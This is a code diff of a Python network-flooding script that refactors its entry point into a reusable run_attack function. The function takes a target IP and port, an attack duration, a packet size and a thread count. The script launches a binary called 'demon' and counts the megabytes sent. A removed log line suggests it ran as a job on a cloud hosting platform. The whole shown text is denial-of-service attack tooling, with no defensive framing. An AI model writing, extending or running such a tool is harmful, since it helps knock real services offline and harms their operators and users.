@@ -5,17 +5,8 @@ import time
 import threading
 import socket
 
-def get_env(key, default):
-    return os.getenv(key, default)
-
-def main():
-    ip = get_env('TARGET_IP', '127.0.0.1')
-    port = int(get_env('TARGET_PORT', 80))
-    duration = int(get_env('ATTACK_DURATION', 1200))
-    size = int(get_env('PACKET_SIZE', 1200))
-    threads = int(get_env('THREADS', 300))
-
-    print(f"[Northflank Job] Target: {ip}:{port}, Duration: {duration}s")
+def run_attack(ip, port, duration, size, threads):
+    print(f"[Attack] Target: {ip}:{port}, Duration: {duration}s")
 
     if os.path.exists("demon"):
         os.chmod("demon", 0o755)
@@ -57,6 +48,3 @@ def main():
     for t in ts:
         t.join(timeout=2)
     print(f"Sent: {total_sent / (1024*1024):.2f} MB")
-
-if __name__ == "__main__":
-    main()
